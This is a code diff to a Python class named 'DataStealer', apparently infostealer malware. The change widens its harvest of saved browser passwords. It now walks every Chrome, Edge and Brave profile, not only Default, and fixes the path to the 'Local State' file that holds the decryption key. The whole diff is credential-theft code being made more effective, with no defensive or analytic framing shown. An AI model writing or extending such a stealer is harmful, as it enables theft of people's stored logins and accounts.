@@ -63,7 +63,7 @@ class DataStealer:
         """Extract passwords from a specific browser profile"""
         results = []
         login_data_path = os.path.join(profile_path, "Login Data")
-        local_state_path = os.path.join(os.path.dirname(os.path.dirname(profile_path)), "Local State")
+        local_state_path = os.path.join(os.path.dirname(profile_path), "Local State")
         
         if not os.path.exists(login_data_path):
             return results
@@ -98,19 +98,33 @@ class DataStealer:
         return results
 
     def get_all_passwords(self):
-        """Scans multiple browsers for passwords"""
+        """Scans multiple browsers and profiles for passwords"""
         all_creds = []
         appdata = os.getenv("LOCALAPPDATA")
         
         browsers = {
-            "Chrome": os.path.join(appdata, "Google", "Chrome", "User Data", "Default"),
-            "Edge": os.path.join(appdata, "Microsoft", "Edge", "User Data", "Default"),
-            "Brave": os.path.join(appdata, "BraveSoftware", "Brave-Browser", "User Data", "Default")
+            "Chrome": os.path.join(appdata, "Google", "Chrome", "User Data"),
+            "Edge": os.path.join(appdata, "Microsoft", "Edge", "User Data"),
+            "Brave": os.path.join(appdata, "BraveSoftware", "Brave-Browser", "User Data")
         }
         
-        for name, path in browsers.items():
-            if os.path.exists(path):
-                all_creds.extend(self.extract_browser_passwords(name, path))
+        for name, user_data_path in browsers.items():
+            if not os.path.exists(user_data_path):
+                continue
+                
+            # Scan for profiles (Default and Profile X)
+            profiles = ["Default"]
+            try:
+                for item in os.listdir(user_data_path):
+                    if item.startswith("Profile ") and os.path.isdir(os.path.join(user_data_path, item)):
+                        profiles.append(item)
+            except:
+                pass
+                
+            for profile in profiles:
+                profile_path = os.path.join(user_data_path, profile)
+                if os.path.exists(os.path.join(profile_path, "Login Data")):
+                    all_creds.extend(self.extract_browser_passwords(f"{name} ({profile})", profile_path))
                 
         return all_creds
 
